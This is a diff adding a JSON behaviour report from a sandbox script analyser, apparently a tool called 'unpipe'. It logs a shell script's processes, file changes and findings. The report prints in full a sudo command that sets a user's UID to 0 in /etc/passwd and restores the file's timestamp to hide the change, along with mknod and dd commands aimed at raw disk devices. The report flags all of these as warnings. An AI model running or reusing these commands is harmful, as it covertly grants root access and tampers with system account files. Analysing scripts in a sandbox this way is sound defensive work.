@@ -1,0 +1,342 @@
+{
+ "unpipe": "0.0.0",
+ "schema": 1,
+ "script": {
+  "source": "file",
+  "sha256": "41f61c573c4e3a1aaf76d4766bf8030c18d70c635366af8c49bfc3ebd62c05a0",
+  "size": 697,
+  "shell": "sh",
+  "args": []
+ },
+ "environment": {
+  "arch": "aarch64",
+  "image": "debian-13.7-f690ed220a14dcec",
+  "user": "user"
+ },
+ "run": {
+  "durationMs": 293,
+  "exitCode": 0,
+  "timedOut": false,
+  "leftovers": [],
+  "integrity": {
+   "complete": true,
+   "problems": []
+  }
+ },
+ "processes": [
+  {
+   "pid": 250,
+   "ppid": 249,
+   "exe": "/usr/bin/dash",
+   "argv": [
+    "sh",
+    "-s",
+    "--"
+   ],
+   "execs": 1,
+   "exit": "exit 0"
+  },
+  {
+   "pid": 252,
+   "ppid": 251,
+   "exe": "/usr/bin/ls",
+   "argv": [
+    "ls",
+    "/sys/block"
+   ],
+   "execs": 1,
+   "exit": "exit 0"
+  },
+  {
+   "pid": 253,
+   "ppid": 251,
+   "exe": "/usr/bin/grep",
+   "argv": [
+    "grep",
+    "-v",
+    "-e",
+    "^loop",
+    "-e",
+    "^ram"
+   ],
+   "execs": 1,
+   "exit": "exit 0"
+  },
+  {
+   "pid": 254,
+   "ppid": 251,
+   "exe": "/usr/bin/head",
+   "argv": [
+    "head",
+    "-1"
+   ],
+   "execs": 1,
+   "exit": "exit 0"
+  },
+  {
+   "pid": 255,
+   "ppid": 250,
+   "exe": "/usr/bin/sudo",
+   "argv": [
+    "sudo",
+    "dd",
+    "if=/dev/null",
+    "of=/dev/wda",
+    "bs=1",
+    "count=0",
+    "conv=notrunc",
+    "status=none"
+   ],
+   "execs": 1,
+   "exit": "exit 0"
+  },
+  {
+   "pid": 256,
+   "ppid": 255,
+   "exe": "/usr/sbin/unix_chkpwd",
+   "argv": [
+    "/usr/sbin/unix_chkpwd",
+    "user",
+    "chkexpiry"
+   ],
+   "execs": 1,
+   "exit": "exit 0"
+  },
+  {
+   "pid": 257,
+   "ppid": 255,
+   "exe": "/usr/bin/dd",
+   "argv": [
+    "dd",
+    "if=/dev/null",
+    "of=/dev/wda",
+    "bs=1",
+    "count=0",
+    "conv=notrunc",
+    "status=none"
+   ],
+   "execs": 1,
+   "exit": "exit 0"
+  },
+  {
+   "pid": 258,
+   "ppid": 250,
+   "exe": "/usr/bin/sudo",
+   "argv": [
+    "sudo",
+    "mknod",
+    "/tmp/unpipe-disk",
+    "b",
+    "254",
+    "0"
+   ],
+   "execs": 1,
+   "exit": "exit 0"
+  },
+  {
+   "pid": 259,
+   "ppid": 258,
+   "exe": "/usr/sbin/unix_chkpwd",
+   "argv": [
+    "/usr/sbin/unix_chkpwd",
+    "user",
+    "chkexpiry"
+   ],
+   "execs": 1,
+   "exit": "exit 0"
+  },
+  {
+   "pid": 260,
+   "ppid": 258,
+   "exe": "/usr/bin/mknod",
+   "argv": [
+    "mknod",
+    "/tmp/unpipe-disk",
+    "b",
+    "254",
+    "0"
+   ],
+   "execs": 1,
+   "exit": "exit 0"
+  },
+  {
+   "pid": 261,
+   "ppid": 250,
+   "exe": "/usr/bin/sudo",
+   "argv": [
+    "sudo",
+    "sh",
+    "-c",
+    "t=$(stat -c %y /etc/passwd) && sed -i \"s/^user:x:1000:/user:x:0000:/\" /etc/passwd && touch -d \"$t\" /etc/passwd"
+   ],
+   "execs": 1,
+   "exit": "exit 0"
+  },
+  {
+   "pid": 262,
+   "ppid": 261,
+   "exe": "/usr/sbin/unix_chkpwd",
+   "argv": [
+    "/usr/sbin/unix_chkpwd",
+    "user",
+    "chkexpiry"
+   ],
+   "execs": 1,
+   "exit": "exit 0"
+  },
+  {
+   "pid": 263,
+   "ppid": 261,
+   "exe": "/usr/bin/dash",
+   "argv": [
+    "sh",
+    "-c",
+    "t=$(stat -c %y /etc/passwd) && sed -i \"s/^user:x:1000:/user:x:0000:/\" /etc/passwd && touch -d \"$t\" /etc/passwd"
+   ],
+   "execs": 1,
+   "exit": "exit 0"
+  },
+  {
+   "pid": 264,
+   "ppid": 263,
+   "exe": "/usr/bin/stat",
+   "argv": [
+    "stat",
+    "-c",
+    "%y",
+    "/etc/passwd"
+   ],
+   "execs": 1,
+   "exit": "exit 0"
+  },
+  {
+   "pid": 265,
+   "ppid": 263,
+   "exe": "/usr/bin/sed",
+   "argv": [
+    "sed",
+    "-i",
+    "s/^user:x:1000:/user:x:0000:/",
+    "/etc/passwd"
+   ],
+   "execs": 1,
+   "exit": "exit 0"
+  },
+  {
+   "pid": 266,
+   "ppid": 263,
+   "exe": "/usr/bin/touch",
+   "argv": [
+    "touch",
+    "-d",
+    "2026-12-19 17:08:22.662025180 +0000",
+    "/etc/passwd"
+   ],
+   "execs": 1,
+   "exit": "exit 0"
+  }
+ ],
+ "files": {
+  "created": [
+   {
+    "path": "/home/user/.sudo_as_admin_successful",
+    "content": true,
+    "trusted": true,
+    "type": "f",
+    "mode": "644",
+    "size": 0,
+    "uid": 1000,
+    "sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+    "by": "sudo (pid 255)"
+   },
+   {
+    "path": "/tmp/unpipe-disk",
+    "content": true,
+    "trusted": true,
+    "type": "b",
+    "mode": "644",
+    "size": 0,
+    "uid": 0,
+    "by": "mknod (pid 260)"
+   }
+  ],
+  "modified": [
+   {
+    "path": "/etc/passwd",
+    "content": true,
+    "trusted": true,
+    "type": "f",
+    "mode": "644",
+    "size": 951,
+    "uid": 0,
+    "sha256": "f987f1a1e3d1bfc223ef545d549df84ab578cb24e3334b901d2f45750c766ba6",
+    "disguised": true,
+    "by": "touch (pid 266)"
+   },
+   {
+    "path": "/home",
+    "content": false,
+    "trusted": true,
+    "type": "d",
+    "mode": "755",
+    "size": 4096,
+    "uid": 0
+   },
+   {
+    "path": "/home/user",
+    "content": false,
+    "trusted": true,
+    "type": "d",
+    "mode": "700",
+    "size": 4096,
+    "uid": 1000
+   }
+  ],
+  "deleted": [],
+  "transient": []
+ },
+ "network": {
+  "lookups": [],
+  "connections": []
+ },
+ "findings": [
+  {
+   "severity": "warn",
+   "kind": "access.accounts",
+   "message": "changes user accounts",
+   "evidence": [
+    "/etc/passwd"
+   ]
+  },
+  {
+   "severity": "warn",
+   "kind": "disk.raw",
+   "message": "writes to disk devices or makes device nodes (changes under the file system)",
+   "evidence": [
+    "mknod block device /tmp/unpipe-disk ← mknod (pid 260)"
+   ]
+  },
+  {
+   "severity": "warn",
+   "kind": "files.disguised",
+   "message": "changes files but keeps their size and modification time (only a hash shows it, as if to hide it)",
+   "evidence": [
+    "/etc/passwd"
+   ]
+  },
+  {
+   "severity": "notice",
+   "kind": "exec.sudo",
+   "message": "runs commands as root (sudo/su)",
+   "evidence": [
+    "sudo dd if=/dev/null of=/dev/wda bs=1 count=0 conv=notrunc status=none",
+    "sudo mknod /tmp/unpipe-disk b 254 0",
+    "sudo sh -c t=$(stat -c %y /etc/passwd) && sed -i \"s/^user:x:1000:/user:x:0000:/\" /etc/passwd && touch -d \"$t\" /etc/passwd"
+   ]
+  }
+ ],
+ "output": {
+  "stdout": "",
+  "stderr": ""
+ }
+}
